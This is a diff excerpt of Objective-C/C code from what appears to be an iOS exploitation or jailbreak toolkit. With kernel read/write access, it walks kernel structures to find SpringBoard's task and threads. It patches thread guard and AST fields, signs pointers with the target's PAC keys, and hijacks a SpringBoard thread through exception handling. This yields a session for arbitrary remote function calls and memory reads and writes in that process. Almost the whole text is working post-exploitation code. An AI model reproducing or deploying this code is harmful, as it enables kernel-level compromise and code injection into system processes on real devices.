+        &gRCDuoGeneralGeneration, 1, memory_order_acq_rel) + 1;
+    pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+
+    RCLog(logger,
+          @"RC DUO GENERAL_READY pid=%d gadget=0x%016llx arg=x%u",
+          (int)targetPID, gadget, (unsigned)gadgetArg);
+
+    for (;;) {
+        RCDuoGeneralCommandKind kind = RCDuoGeneralCommandNone;
+        char name[256] = {0};
+        uint64_t address = 0;
+        uint64_t args[8] = {0, 0, 0, 0, 0, 0, 0, 0};
+        uint64_t targetAddress = 0;
+        void *buffer = NULL;
+        size_t size = 0;
+
+        pthread_mutex_lock(&gRCDuoGeneral.mutex);
+        while (!gRCDuoGeneral.commandPending && !gRCDuoGeneral.stop) {
+            pthread_cond_wait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex);
+        }
+        if (gRCDuoGeneral.stop) {
+            gRCDuoGeneral.commandPending = NO;
+            pthread_cond_broadcast(&gRCDuoGeneral.cond);
+            pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+            break;
+        }
+        kind = gRCDuoGeneral.commandKind;
+        memcpy(name, gRCDuoGeneral.name, sizeof(name));
+        address = gRCDuoGeneral.address;
+        memcpy(args, gRCDuoGeneral.args, sizeof(args));
+        targetAddress = gRCDuoGeneral.targetAddress;
+        buffer = gRCDuoGeneral.buffer;
+        size = gRCDuoGeneral.size;
+        gRCDuoGeneral.commandPending = NO;
+        gRCDuoGeneral.commandDone = NO;
+        pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+
+        BOOL ok = NO;
+        NSError *commandError = nil;
+        uint64_t result = 0;
+        switch (kind) {
+            case RCDuoGeneralCommandCallName: {
+                uint64_t function = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT,
+                                                              name);
+                if (!function) {
+                    commandError = RCError(187,
+                        [NSString stringWithFormat:
+                            @"general-session symbol %s was not local", name]);
+                    break;
+                }
+                ok = RCDuoRemoteDispatch(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, function, args, 8, NULL, 0, &result, logger,
+                    &commandError, @"general-session:call-name");
+                break;
+            }
+            case RCDuoGeneralCommandCallAddress:
+                ok = RCDuoRemoteDispatch(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, address, args, 8, NULL, 0, &result, logger,
+                    &commandError, @"general-session:call-address");
+                break;
+            case RCDuoGeneralCommandRead:
+                ok = RCDuoGeneralReadTarget(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, gadget, gadgetArg, targetAddress, buffer,
+                    size, logger, &commandError);
+                break;
+            case RCDuoGeneralCommandWrite:
+                ok = RCDuoGeneralWriteTarget(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, scratch, setjmpFn, memcpyFn, targetAddress,
+                    buffer, size, logger, &commandError);
+                break;
+            default:
+                commandError = RCError(188,
+                    @"general-session received an unknown command");
+                break;
+        }
+
+        pthread_mutex_lock(&gRCDuoGeneral.mutex);
+        gRCDuoGeneral.commandOK = ok;
+        gRCDuoGeneral.result = result;
+        if (!ok) RCDuoGeneralStoreErrorLocked(commandError.code, commandError);
+        else {
+            gRCDuoGeneral.errorCode = 0;
+            gRCDuoGeneral.errorMessage[0] = '\0';
+        }
+        gRCDuoGeneral.commandDone = YES;
+        pthread_cond_broadcast(&gRCDuoGeneral.cond);
+        pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+    }
+
+    if (workerReadSession) {
+        RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO, NULL);
+    }
+
+    pthread_mutex_lock(&gRCDuoGeneral.mutex);
+    gRCDuoGeneral.ready = NO;
+    gRCDuoGeneral.active = NO;
+    pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+    return YES;
+}
+
+static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
+                               BOOL runMemoryProbe, BOOL runGeneralSession,
+                               BOOL targetNonMain,
+                               void (^progress)(NSInteger),
+                               pid_t *remotePID, krw_log_block_t logger,
+                               NSError **error) {
+    if (!krw_duo_remotecall_milestone_is_supported()) {
+        if (error) *error = RCError(1,
+            @"RemoteCall milestone requires an exact supported x1 build");
+        return NO;
+    }
+    // An arm64 slice can execute PACIA as a no-op on this device. Reject it
+    // before touching the target, even if a future carrier clears the gate.
+    if (!krw_duo_pac_self_test(NULL, error)) return NO;
+    if (!krw_is_ready()) {
+        if (error) *error = RCError(2, @"KRW is not initialized");
+        return NO;
+    }
+    KRWInfo info = krw_info();
+    // Run 49 proved the complete queued handoff with a foreground worker on
+    // owned threads. The capability bit describes the controller's local
+    // carrier and remains unset. Require the authenticated live worker here
+    // so every read, write, and quiesce in this call uses that carrier.
+    if (!gRCDuoWorkerIO || gRCDuoWorkerIO->fd < 0 ||
+        gRCDuoWorkerIO->pendingScriptSequence ||
+        gRCDuoWorkerIO->slide != info.kernelSlide ||
+        gRCDuoWorkerIO->base != info.kernelBase) {
+        if (error) *error = RCError(68,
+            @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
+        return NO;
+    }
+    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead) ||
+        !(info.capabilities & KRWCapabilityArbitraryMappedWrite)) {
+        if (error) *error = RCError(3, @"mapped kernel read/write unavailable");
+        return NO;
+    }
+
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    NSError *operationError = nil;
+    mach_port_t selfThreadMach = MACH_PORT_NULL;
+    mach_port_t dummyThreadMach = MACH_PORT_NULL;
+    mach_port_t exceptionPort = MACH_PORT_NULL;
+    uint64_t selfProc = 0, selfTask = 0, selfThread = 0;
+    uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
+    uint64_t targetListHead = 0, targetPrev = 0, targetExpectedPrev = 0;
+    uint32_t targetCtid = 0;
+    uint32_t selfSharedCacheSlide = 0, targetSharedCacheSlide = 0;
+    uint64_t dummyThread = 0, dummyTro = 0;
+    uint64_t targetRopKey = 0, targetJopKey = 0;
+    uint64_t targetOriginalOptions = 0;
+    uint64_t targetOriginalMachineFlagsWord = 0;
+    uint64_t originalActionsPointer = 0;
+    uint64_t originalGuardWord = 0;
+    uint64_t originalMachInfo = 0, originalCode = 0, originalASTWord = 0;
+    uint64_t guardWordAddress = 0, deliverGuardWord = 0;
+    uint64_t machInfoAddress = 0, codeAddress = 0, astWordAddress = 0;
+    uint64_t guardCode = 0, machInfo = RCOSReasonGuard;
+    uint64_t astBit = 0, astWord = 0;
+    BOOL actionsMayBeInstalled = NO;
+    BOOL dummyMutexSafe = YES;
+    BOOL guardPatched = NO, guardFieldsPatched = NO;
+    BOOL injectionPatched = NO;
+    BOOL readSessionOpen = NO, postWakeRestored = NO;
+    BOOL firstExceptionReceived = NO, firstExceptionReplied = NO;
+    BOOL returnExceptionReceived = NO, returnExceptionReplied = NO;
+    BOOL targetParked = NO;
+    BOOL postTargetQuiesced = NO;
+    BOOL targetNoPtrauthEnabled = NO;
+    RCDuoPACSigner pacSigner;
+    RCInitializePACSigner(&pacSigner);
+    RCDuoExceptionMessage firstException = {0};
+    RCDuoExceptionMessage returnException = {0};
+    BOOL success = NO;
+
+    gRCProcFindLogger = logger;
+    RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
+    if (runOverlay && progress) progress(0);
+    pid_t springBoardPID = RCTargetPIDFromArguments();
+    if (!RCReadSessionBegin(&operationError,
+                            @"remote-call discovery")) goto cleanup;
+    readSessionOpen = YES;
+    if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
+                            &operationError)) goto cleanup;
+    if (springBoardPID > 1) {
+        if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
+                                &targetProc, &operationError)) goto cleanup;
+    } else if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
+                                    &targetProc, &springBoardPID,
+                                    &operationError)) {
+        goto cleanup;
+    }
+    RCDeriveProcTaskOffset(selfProc);
+    RCDeriveProcTaskOffset(targetProc);
+    selfTask = selfProc + o->proc_task;
+    targetTask = targetProc + o->proc_task;
+    RCDiscoverTaskSharedSlideOffset(selfTask, targetTask, logger);
+    if (!RCRead32(selfTask + o->task_shared_region_slide,
+                  &selfSharedCacheSlide, &operationError,
+                  @"remote-call self shared-cache slide") ||
+        !RCRead32(targetTask + o->task_shared_region_slide,
+                  &targetSharedCacheSlide, &operationError,
+                  @"remote-call target shared-cache slide")) {
+        goto cleanup;
+    }
+    selfThreadMach = mach_thread_self();
+    if (!MACH_PORT_VALID(selfThreadMach) ||
+        !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread,
+                              &operationError)) goto cleanup;
+
+    char targetName[17] = {0};
+    if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
+                &operationError, @"SpringBoard proc name") ||
+        strcmp(targetName, "SpringBoard") != 0) {
+        if (!operationError) operationError = RCError(40,
+            @"kernel PID hash did not resolve SpringBoard");
+        goto cleanup;
+    }
+    targetListHead = targetTask + o->task_threads;
     targetExpectedPrev = targetListHead;
     if (!RCReadPointer(targetListHead, &targetThread,
                        &operationError, @"SpringBoard first thread")) {
         goto cleanup;
     }
-
-    uint64_t firstThreadForFallback = targetThread;
     if (targetNonMain) {
+        uint64_t firstThread = targetThread;
         uint64_t secondThread = 0;
-        if (!RCReadPointer(firstThreadForFallback + o->thread_task_threads,
-                           &secondThread, &operationError,
-                           @"SpringBoard second thread") ||
+        if (!RCReadPointer(firstThread + o->thread_task_threads, &secondThread,
+                           &operationError, @"SpringBoard second thread") ||
             !secondThread) {
             if (!operationError) operationError = RCError(41,
                 @"SpringBoard has no non-main target thread");
@@ -7710,7 +10760,7 @@ static BOOL RCAcquireTargetTaskPort(
         /* This kernel's thread_task_threads prev link stores the previous
          * thread pointer for non-first threads (the first thread's prev is
          * the task's thread-list head address). */
-        targetExpectedPrev = firstThreadForFallback;
+        targetExpectedPrev = firstThread;
     }
 
     /*
@@ -7724,13 +10774,11 @@ static BOOL RCAcquireTargetTaskPort(
     const uint64_t astBitForSelection =
         (uint64_t)RCASTGuard << ((o->thread_ast & 7U) * 8U);
     BOOL cleanThreadSelected = NO;
-    unsigned candidateCount = 0;
     uint64_t selectionThread = targetThread;
     uint64_t selectionExpectedPrev = targetExpectedPrev;
     for (unsigned candidateIndex = 0;
          candidateIndex < 64 && selectionThread;
          ++candidateIndex) {
-        ++candidateCount;
         uint64_t candidateASTWord = 0;
         if (!RCRead64(selectionThread + astWordOffsetForSelection,
                       &candidateASTWord, &operationError,
@@ -7760,36 +10808,7 @@ static BOOL RCAcquireTargetTaskPort(
         selectionExpectedPrev = selectionThread;
         selectionThread = nextThread;
     }
-
-    /*
-     * If every non-main worker is already carrying an unrelated guard AST,
-     * the first thread is the only remaining verified SpringBoard candidate.
-     * Use it only when its AST bit is clear; never clear a pre-existing bit.
-     */
-    if (!cleanThreadSelected && targetNonMain && firstThreadForFallback) {
-        uint64_t firstASTWord = 0;
-        ++candidateCount;
-        if (!RCRead64(firstThreadForFallback + astWordOffsetForSelection,
-                      &firstASTWord, &operationError,
-                      @"SpringBoard first-thread AST fallback")) {
-            goto cleanup;
-        }
-        RCLog(logger,
-              @"RC DUO TARGET_SELECT fallback_first thread=0x%016llx ast=0x%016llx clean=%d",
-              firstThreadForFallback, firstASTWord,
-              (firstASTWord & astBitForSelection) == 0);
-        if ((firstASTWord & astBitForSelection) == 0) {
-            targetThread = firstThreadForFallback;
-            targetExpectedPrev = targetListHead;
-            cleanThreadSelected = YES;
-        }
-    }
-
     if (!cleanThreadSelected) {
-        RCLog(logger,
-              @"RC DUO TARGET_SELECT no_clean nonMain=%d scanned=%u ast_offset=0x%x ast_bit=0x%016llx",
-              targetNonMain, candidateCount, o->thread_ast,
-              astBitForSelection);
         operationError = RCError(63,
             @"SpringBoard had no clean thread available for RemoteCall");
         goto cleanup;
